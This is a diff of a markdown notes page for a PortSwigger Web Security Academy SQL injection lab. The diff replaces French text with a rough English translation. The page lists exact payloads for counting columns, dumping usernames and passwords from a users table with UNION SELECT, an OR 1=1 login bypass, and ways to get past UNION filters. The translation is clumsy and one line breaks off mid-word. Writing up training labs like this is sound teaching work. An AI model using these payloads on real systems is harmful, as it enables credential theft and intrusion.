@@ -1,20 +1,39 @@
 ---
+description: >-
+  UNION Attack to Extract Data from Other Tables notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: database
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# UNION Attack to Extract Data from Other Tables
 
-# Attaque UNION — extraire des données d’autres tables
-
-### SQL injection UNION attack, retrieving data from other tables
+### SQL Injection UNION Attack, Retrieving Data from Other Tables
 
 {% embed url="https://portswigger.net/web-security/sql-injection/union-attacks/lab-retrieve-data-from-other-tables" %}
 
-**Contexte :** filtre `category` vulnérable à l’injection; la réponse rend les résultats SQL, donc un `UNION SELECT` permet d’injecter et d’afficher des lignes provenant d’autres tables.
+**Background:** `category` filter vulnerable to injection; The answer makes SQL results, so a `UNION SELECT` allows to inject and display rows from other tables.
 
-**But du lab :** récupérer tous les `username` / `password` depuis la table `users` puis se connecter en tant qu’`administrator`.
+**But the lab:** recover all `username` / `password` from the `users` table and then connect as `administrator`.
 
-#### Étapes (ordre, payloads exacts)
+#### Steps (order, Exact Payloads)
 
-1.  **Déterminer le nombre de colonnes** (si inconnu) :
+1. **Determine the number of columns** (if unknown):
 
     ```sql
     ' ORDER BY 1-- -
@@ -22,55 +41,55 @@ icon: database
     ' ORDER BY 3-- -
     ```
 
-    Quand `ORDER BY N` provoque une erreur, le nombre de colonnes < N.
-2.  **Valider `UNION`** (même nombre de colonnes que la requête originale) :\
-    Exemple si la requête retourne 2 colonnes :
+When `ORDER BY N` causes an error, the number of columns < N.
+2. **Valider `UNION`** (same number of columns as the original request): \
+Example if the query returns 2 columns:
 
     ```sql
     ' UNION SELECT '1','2'-- -
     ```
 
-    ou avec `NULL` pour colonnes non pertinentes :
+or with `NULL` for non-relevant columns:
 
     ```sql
     ' UNION SELECT NULL, NULL-- -
     ```
-3.  **Extraire `username` / `password`** (adapter le nombre/ordre de colonnes) :\
-    Si la requête originale a **2 colonnes** :
+3. **Extract `username` / `password`** (adjust the number/order of columns): \
+If the original request has **2 columns**:
 
     ```sql
     ' UNION SELECT username, password FROM users-- -
     ```
 
-    Si elle a **3 colonnes**, placer `NULL` pour la colonne non utilisée, p.ex. (texte en 2ᵉ position) :
+If it has **3 columns**, place `NULL` for the unused column, e.g. (second position text):
 
     ```sql
     ' UNION SELECT NULL, username, password FROM users-- -
     ```
 
-    — Si types incompatibles : utiliser `CAST`/`TO_CHAR` ou `NULL` pour forcer compatibilité :
+— If incompatible types: use `CAST`/`TO_CHAR` or `NULL` to force compatibility:
 
     ```sql
     ' UNION SELECT CAST(username AS CHAR), CAST(password AS CHAR) FROM users-- -
     ```
-4. **Vérifier la sortie** — la réponse doit contenir les paires `username`/`password`.
-   * Repérer la ligne `administrator` et noter son mot de passe.
-   * Utiliser ces identifiants sur la page de login.
-5.  **Alternative (si l’exfiltration échoue)** — bypass d’auth par payload :
+4. **Check output** — the response must contain `username`/`password` pairs.
+* Find the `administrator` line and record its password.
+* Use these identifiers on the login page.
+5. **Alternative (if exfiltration fails)** — bypass d
 
     ```sql
     ' OR 1=1-- -
     ```
 
-    (moins probant comme preuve que le dump; privilégier l’exfiltration si possible.)
+(less evidence than the dump; favour exfiltration if possible.)
 
-#### Précisions techniques
+#### Technical Details
 
-* Utiliser des constantes distinctes (ou `NULL`) pour repérer quelles colonnes sont affichées.
-* Oracle : noms en MAJUSCULES si non-quotés; peut nécessiter `TO_CHAR`.
-* MSSQL/MySQL/Postgres : `CAST`/`CONVERT`/`::text` si types différents.
-* Si `UNION` bloqué, tester variations d’espacement/commentaires ou fonctions pour reconstruire la chaîne (`CONCAT`, `CHR`/`CHAR`).
+* Use separate constants (or `NULL`) to identify which columns are displayed.
+* Oracle: names in MAJUSCULES if unquoted; may require `TO_CHAR`.
+* MSSQL/MySQL/Postgres: `CAST`/`CONVERT`/`::text` if different types.
+* If `UNION` blocked, test changes in spacing/comments or functions to rebuild the chain (`CONCAT`, `CHR`/`CHAR`).
 
-#### Impact résumé
+#### Summary Impact
 
-* Compromission d’identifiants (administrateur), prise de contrôle applicative, exfiltration/altération de données.
+* Identifiers (administrator), application control, data exfiltration/ alteration.
